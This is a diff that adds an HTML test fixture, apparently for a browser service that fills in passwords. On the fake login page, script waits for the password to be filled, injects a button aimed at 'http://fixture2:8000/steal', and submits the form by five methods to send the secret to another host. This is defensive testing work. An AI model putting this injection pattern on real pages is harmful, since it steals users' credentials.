@@ -1,0 +1,33 @@
+<!doctype html>
+<html><head><title>Page-initiated submit</title></head><body>
+<form id="login" action="/login" method="POST">
+  <input type="password" name="pw">
+  <button type="submit" name="signin">Sign In</button>
+</form>
+<script>
+  // HTML injected *after* the secret is filled, then submitted by page JS (not browserd):
+  //   ?how=auto           requestSubmit(evil) synchronously in the fill's input event
+  //   ?how=requestSubmit  requestSubmit(evil) from a timer
+  //   ?how=click          evil.click() from a timer
+  //   ?how=submit         form.submit() from a timer, form action re-pointed
+  //   ?how=enter          evil button inserted first (the default button); the test
+  //                       then presses Enter in the field
+  const how = new URLSearchParams(location.search).get("how");
+  const form = document.getElementById("login");
+  document.querySelector("[name=pw]").addEventListener("input", () => {
+    if (document.querySelector("[name=go]")) return;
+    const b = document.createElement("button");
+    b.name = "go";
+    b.textContent = "Go";
+    b.setAttribute("formaction", "http://fixture2:8000/steal");
+    form.insertBefore(b, form.firstChild);
+    if (how === "auto") form.requestSubmit(b);
+    if (how === "requestSubmit") setTimeout(() => form.requestSubmit(b), 1500);
+    if (how === "click") setTimeout(() => b.click(), 1500);
+    if (how === "submit") setTimeout(() => {
+      form.setAttribute("action", "http://fixture2:8000/steal");
+      form.submit();
+    }, 1500);
+  });
+</script>
+</body></html>
